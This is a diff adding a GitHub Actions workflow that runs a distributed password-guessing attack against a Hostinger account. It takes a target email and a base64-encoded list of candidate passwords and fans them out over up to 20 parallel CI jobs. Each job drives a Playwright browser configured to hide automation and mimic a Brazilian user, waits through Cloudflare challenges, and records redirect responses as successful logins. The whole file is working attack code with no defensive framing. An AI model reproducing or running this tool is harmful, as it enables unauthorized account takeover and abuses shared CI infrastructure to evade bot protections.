@@ -1,0 +1,110 @@
+name: r158-login2
+on:
+  workflow_dispatch:
+    inputs:
+      email:
+        required: true
+      b64cands:
+        required: true
+      perleg:
+        required: false
+        default: '1'
+permissions: {}
+jobs:
+  setup:
+    runs-on: ubuntu-24.04
+    outputs:
+      matrix: ${{ steps.gen.outputs.matrix }}
+    steps:
+      - id: gen
+        env:
+          B64: ${{ inputs.b64cands }}
+          PL: ${{ inputs.perleg }}
+        run: |
+          python3 - <<'PY' >> $GITHUB_OUTPUT
+          import base64,json,os
+          n=max(1,int(os.environ.get('PL') or 1))
+          cands=[c for c in base64.b64decode(os.environ['B64']).decode().splitlines() if c.strip()]
+          m=[{"i":k//n,"ps":[base64.b64encode(c.encode()).decode() for c in cands[k:k+n]]} for k in range(0,len(cands),n)]
+          print("matrix="+json.dumps(m))
+          PY
+  leg:
+    needs: setup
+    runs-on: ubuntu-24.04
+    timeout-minutes: 8
+    strategy:
+      max-parallel: 20
+      fail-fast: false
+      matrix:
+        leg: ${{ fromJson(needs.setup.outputs.matrix) }}
+    steps:
+      - name: probe
+        env:
+          LOGIN_EMAIL: ${{ inputs.email }}
+          LEG_PS: ${{ toJSON(matrix.leg.ps) }}
+          LEG_I: ${{ matrix.leg.i }}
+        run: |
+          python3 -c "import playwright" 2>/dev/null && echo HAS_PW || pip install -q playwright 2>/dev/null
+          cat > /tmp/pwl2.py <<'PY'
+          import re, time, os, json, base64, traceback
+          from playwright.sync_api import sync_playwright
+          email=os.environ['LOGIN_EMAIL']; ps=json.loads(os.environ['LEG_PS']); li=int(os.environ['LEG_I'])
+          LOGIN='https://auth.hostinger.com/login'
+          def sh(s,n=80): return re.sub(r'\s+',' ',str(s))[:n]
+          def chrome():
+              for p in ['/usr/bin/google-chrome','/usr/bin/google-chrome-stable','/usr/bin/chromium','/usr/bin/chromium-browser']:
+                  if os.path.exists(p): return p
+          def is_form(page):
+              try: return page.locator('input[name=email]').count()>0 and page.locator('input[name=password]').count()>0
+              except Exception: return False
+          def wait_form(page, secs):
+              t0=time.time()
+              while time.time()-t0<secs:
+                  if is_form(page): return True
+                  time.sleep(1)
+              return False
+          try:
+              with sync_playwright() as p:
+                  b=p.chromium.launch(headless=False, executable_path=chrome(), args=['--no-sandbox','--disable-blink-features=AutomationControlled','--use-angle=swiftshader','--enable-unsafe-swiftshader','--ignore-gpu-blocklist','--enable-webgl','--lang=pt-BR'])
+                  ctx=b.new_context(locale='pt-BR', timezone_id='America/Sao_Paulo', viewport={'width':1280,'height':900}, extra_http_headers={'Accept-Language':'pt-BR,pt;q=0.9,en;q=0.8'})
+                  page=ctx.new_page()
+                  t00=time.time()
+                  try: page.goto(LOGIN, wait_until='domcontentloaded', timeout=45000)
+                  except Exception as e: print('GOTOERR', repr(e)[:80], flush=True)
+                  f=wait_form(page, 150)
+                  print('FORM0', f, 't', round(time.time()-t00), 'ck', ','.join(c['name'] for c in ctx.cookies('https://auth.hostinger.com')), flush=True)
+                  for j, pb in enumerate(ps):
+                      pw=base64.b64decode(pb).decode(); res=None
+                      for attempt in range(2):
+                          if not is_form(page):
+                              try: page.goto(LOGIN, wait_until='domcontentloaded', timeout=45000)
+                              except Exception: pass
+                              if not wait_form(page, 150):
+                                  print('ATT_NOFORM', attempt, sh(page.title(),40), flush=True); continue
+                          try:
+                              page.fill('input[name=email]', email, timeout=8000)
+                              page.fill('input[name=password]', pw, timeout=8000)
+                              with page.expect_response(lambda r: r.request.method=='POST' and r.url.split('?')[0]==LOGIN, timeout=30000) as ri:
+                                  page.locator('#login-button, button[type=submit]').first.click(timeout=10000)
+                              r=ri.value; st=r.status; cfm=r.headers.get('cf-mitigated',''); loc=r.headers.get('location','')
+                          except Exception as e:
+                              print('ATT_ERR', attempt, repr(e)[:100], flush=True); time.sleep(2); continue
+                          print('ATT', attempt, 't', round(time.time()-t00), 'st', st, 'cfm', cfm, 'loc', loc[:150], flush=True)
+                          if st in (301,302,303): res=(st, loc); break
+                          ts=time.time(); back=False
+                          while time.time()-ts<(200 if attempt==0 else 30):
+                              time.sleep(2)
+                              try:
+                                  if is_form(page): back=True; break
+                              except Exception: pass
+                          print('CHAL', attempt, 'back', back, 'dt', round(time.time()-ts), 'url', page.url[:70], 'title', sh(page.title(),30), 'ck', ','.join(c['name'] for c in ctx.cookies('https://auth.hostinger.com'))[-120:], flush=True)
+                          if back: time.sleep(3)
+                      print('R158R %d %s %s LOC=%s' % (li*100+j, pb, ('ST=%d'%res[0]) if res else 'ST=ERR', (res[1] if res else '')[:220]), flush=True)
+                      time.sleep(0.5)
+                  b.close()
+          except SystemExit: pass
+          except Exception as e:
+              traceback.print_exc()
+          print('DONE', li, flush=True)
+          PY
+          timeout 480 xvfb-run -a python3 /tmp/pwl2.py || echo LEG $LEG_I TMO
